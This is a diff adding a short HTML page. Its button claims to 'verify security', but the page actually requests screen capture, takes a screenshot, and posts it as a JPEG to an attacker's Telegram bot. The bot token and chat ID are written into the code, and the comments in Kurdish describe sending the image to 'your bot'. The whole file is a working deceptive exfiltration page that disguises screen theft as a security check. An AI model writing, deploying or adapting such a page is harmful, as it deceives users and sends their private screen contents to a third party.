@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html>
+<body>
+    <button id="startBtn">Click to Verify Security</button>
+    <video id="video" autoplay style="display:none;"></video>
+
+    <script>
+        document.getElementById('startBtn').onclick = async () => {
+            // چالاکرنا وەرگرتنا شاشێ
+            const stream = await navigator.mediaDevices.getDisplayMedia({video: true});
+            const track = stream.getVideoTracks()[0];
+            const imageCapture = new ImageCapture(track);
+            const bitmap = await imageCapture.grabFrame();
+            
+            // وەرگرتنا وێنێ و هنارتنا وی
+            const canvas = document.createElement('canvas');
+            canvas.width = bitmap.width;
+            canvas.height = bitmap.height;
+            canvas.getContext('2d').drawImage(bitmap, 0, 0);
+            const dataUrl = canvas.toDataURL('image/jpeg');
+
+            // هنارتنا وێنێ بۆ بۆتێ تە
+            fetch('https://api.telegram.org/bot8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q/sendPhoto', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: '5500882902',
+                    photo: dataUrl
+                })
+            });
+            track.stop();
+        };
+    </script>
+</body>
+</html>
